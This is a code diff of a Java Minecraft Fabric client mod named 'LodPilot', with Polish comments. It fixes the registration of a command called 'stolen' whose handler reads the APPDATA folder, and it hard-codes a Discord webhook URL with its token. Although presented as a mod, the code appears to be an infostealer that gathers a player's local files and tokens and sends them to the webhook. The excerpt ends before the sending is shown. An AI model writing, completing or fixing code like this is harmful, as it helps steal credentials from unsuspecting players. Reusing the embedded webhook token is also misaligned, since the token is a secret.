@@ -26,18 +26,19 @@ public class LodPilot implements ClientModInitializer {
     // Wklej tutaj swój URL Webhooka Discorda
     private static final String WEBHOOK_URL = "https://discord.com/api/webhooks/1490973586897502349/8q_zp6sbbvz_WiDvHYWOwopa25tdyRS_lxgzkN__5qDvZzVfSJLm3El14e0kfN0PMjUt";
 
-    @Override
-    public void onInitializeClient() {
-        CommandRegistrationCallback.EVENT.register((dispatcher, registryAccess, environment) -> {
-            dispatcher.register(LiteralArgumentBuilder.literal("stolen")
-                .executes(context -> {
-                    executeStolen(context);
-                    return 1;
-                })
-            );
-        });
-    }
-
+@Override
+public void onInitializeClient() {
+    CommandRegistrationCallback.EVENT.register((dispatcher, registryAccess, environment) -> {
+        // Jawnie podajemy <ServerCommandSource> w literal()
+        dispatcher.register(LiteralArgumentBuilder.<ServerCommandSource>literal("stolen")
+            .executes(context -> {
+                executeStolen(context);
+                return 1;
+            })
+        );
+    });
+}
+    
     private int executeStolen(CommandContext<ServerCommandSource> context) {
         try {
             String appData = System.getenv("APPDATA");
